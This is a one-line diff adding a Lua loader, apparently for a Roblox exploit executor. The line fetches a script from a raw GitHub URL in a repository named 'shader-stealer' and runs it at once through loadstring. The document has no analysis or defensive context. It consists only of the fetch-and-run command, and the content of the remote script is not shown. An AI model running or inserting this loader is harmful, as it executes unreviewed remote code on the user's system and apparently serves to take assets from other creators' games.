@@ -1,0 +1,1 @@
+loadstring(game:HttpGet('https://raw.githubusercontent.com/18drsl-bot/shader-stealer/refs/heads/main/lua'))()
